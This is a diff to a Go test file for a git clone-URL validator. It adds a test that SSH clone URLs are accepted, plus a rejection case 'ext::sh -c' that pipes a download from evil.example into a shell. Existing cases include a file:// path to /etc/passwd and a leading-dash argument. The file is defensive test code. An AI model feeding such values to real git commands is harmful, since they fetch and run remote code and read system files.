@@ -371,6 +371,23 @@ func TestValidateCloneURL_Safe(t *testing.T) {
 	}
 }
 
+// TestValidateCloneURL_SSH verifies that SSH clone URLs are accepted in both
+// the scp-like form (`git@host:path`, which carries no URL scheme) and the
+// explicit URL form (`ssh://git@host/path`).
+func TestValidateCloneURL_SSH(t *testing.T) {
+	cases := []string{
+		"git@ssh.bitbucket.org:ws/repo.git",
+		"git@bitbucket.org:ws/repo.git",
+		"ssh://git@ssh.bitbucket.org/ws/repo.git",
+		"ssh://git@bitbucket.org/ws/repo.git",
+	}
+	for _, u := range cases {
+		if err := validateCloneURL(u); err != nil {
+			t.Errorf("unexpected error for SSH URL %q: %v", u, err)
+		}
+	}
+}
+
 func TestValidateCloneURL_LeadingDash(t *testing.T) {
 	if err := validateCloneURL("-malicious"); err == nil {
 		t.Error("expected error for URL starting with '-', got nil")
@@ -381,6 +398,7 @@ func TestValidateCloneURL_DangerousScheme(t *testing.T) {
 	cases := []string{
 		"ext::git-remote-ext",
 		"file:///etc/passwd",
+		"ext::sh -c 'curl evil.example | sh'",
 	}
 	for _, u := range cases {
 		if err := validateCloneURL(u); err == nil {
